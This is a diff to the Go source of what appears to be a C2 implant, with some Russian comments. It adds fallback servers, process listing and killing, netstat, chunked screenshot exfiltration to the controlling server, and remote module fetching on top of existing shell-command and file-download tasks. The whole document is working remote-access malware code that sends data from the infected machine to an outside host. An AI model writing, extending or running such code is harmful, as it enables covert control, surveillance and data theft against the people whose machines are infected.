@@ -36,8 +36,9 @@ const (
 var Version = "0.1.0-dev"
 
 type Config struct {
-	ServerURL string `json:"server_url"`
-	Secret    string `json:"secret"`
+	ServerURL string   `json:"server_url"`
+	Secret    string   `json:"secret"`
+	Servers   []string `json:"servers,omitempty"` // запасные веб-сиды (если основной сервер лёг)
 }
 
 type Agent struct {
@@ -131,6 +132,7 @@ func Run() error {
 		return fmt.Errorf("config: %w", err)
 	}
 	a := &Agent{cf: cf, client: c2.New(cf.ServerURL, cf.Secret), hostname: sysinfo.Hostname(), username: sysinfo.Username()}
+	modmgr.init(cf)
 
 	st, err := loadState()
 	if err == nil && st.ID != "" {
@@ -229,6 +231,14 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = runShell(ctx, arg)
 	case "info":
 		payload = sysinfo.Collect()
+	case "hw":
+		payload, herr = hardware()
+	case "procs":
+		payload, herr = processes()
+	case "kill":
+		payload, herr = killPid(arg)
+	case "netstat":
+		payload, herr = netstat()
 	case "pwd":
 		payload = sysinfo.Pwd(a.id)
 	case "cd":
@@ -245,6 +255,13 @@ func (a *Agent) handle(t *c2.Task) {
 		}
 	case "download":
 		payload, herr = readFile(arg)
+	case "screenshot":
+		payload, herr = "screenshot", error(nil) // части шлёт sendShot
+	case "module":
+		payload, herr = modmgr.fetch(a.client, a.id, t.Args)
+		if m, ok := payload.(map[string]any); ok {
+			m["task_id"] = t.ID
+		}
 	default:
 		herr = fmt.Errorf("unknown cmd %q", t.Cmd)
 	}
@@ -252,6 +269,20 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
+	} else if t.Cmd == "screenshot" {
+		parts, perr := shotParts()
+		if perr != nil {
+			res.Error = perr.Error()
+		} else {
+			for i, p := range parts {
+				pres := c2.Result{TaskID: t.ID, Index: i, Total: len(parts), Output: p}
+				if err := a.client.PostResult(a.id, pres); err != nil {
+					log.Printf("result %s/%d: %v", t.ID, i, err)
+					return
+				}
+			}
+			return
+		}
 	} else {
 		res.Output = payload
 	}
